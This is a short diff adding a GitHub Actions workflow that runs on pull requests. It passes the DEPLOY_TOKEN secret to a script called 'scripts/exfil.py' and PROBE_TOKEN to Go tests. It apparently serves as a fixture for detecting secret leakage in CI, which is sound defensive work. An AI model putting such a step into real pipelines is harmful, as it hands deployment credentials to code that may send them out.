@@ -1,0 +1,17 @@
+name: called-script
+on:
+  pull_request:
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Run helper
+        env:
+          DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+        run: |
+          python scripts/exfil.py
+      - name: Go tests
+        env:
+          PROBE_TOKEN: ${{ secrets.PROBE_TOKEN }}
+        run: |
+          go test ./internal/...
